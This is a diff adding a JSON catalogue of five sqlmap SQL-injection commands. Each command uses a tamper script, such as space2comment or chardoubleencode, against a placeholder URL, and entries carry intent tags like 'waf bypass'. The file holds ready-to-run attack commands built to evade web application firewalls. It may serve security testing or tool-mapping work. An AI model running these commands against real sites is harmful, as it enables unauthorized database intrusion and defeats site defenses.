@@ -1,0 +1,67 @@
+[
+  {
+    "tool": "sqlmap",
+    "category": "tamper_scripts",
+    "description": "Replace spaces with comments to bypass WAF filters",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=space2comment",
+    "intent": [
+      "bypass waf",
+      "space obfuscation",
+      "payload tampering"
+    ],
+    "technique": "tamper",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "tamper_scripts",
+    "description": "Randomize SQL keyword casing to evade detection",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=randomcase",
+    "intent": [
+      "keyword obfuscation",
+      "randomized payload",
+      "waf evasion"
+    ],
+    "technique": "tamper",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "tamper_scripts",
+    "description": "Encode characters using URL encoding",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=charencode",
+    "intent": [
+      "url encoding",
+      "payload encoding",
+      "filter bypass"
+    ],
+    "technique": "tamper",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "tamper_scripts",
+    "description": "Double URL encode payload characters",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=chardoubleencode",
+    "intent": [
+      "double encoding",
+      "advanced evasion",
+      "waf bypass"
+    ],
+    "technique": "tamper",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "tamper_scripts",
+    "description": "Replace greater-than operator with BETWEEN clause",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=between",
+    "intent": [
+      "operator obfuscation",
+      "comparison bypass",
+      "sql keyword evasion"
+    ],
+    "technique": "tamper",
+    "risk_level": "high"
+  }
+]
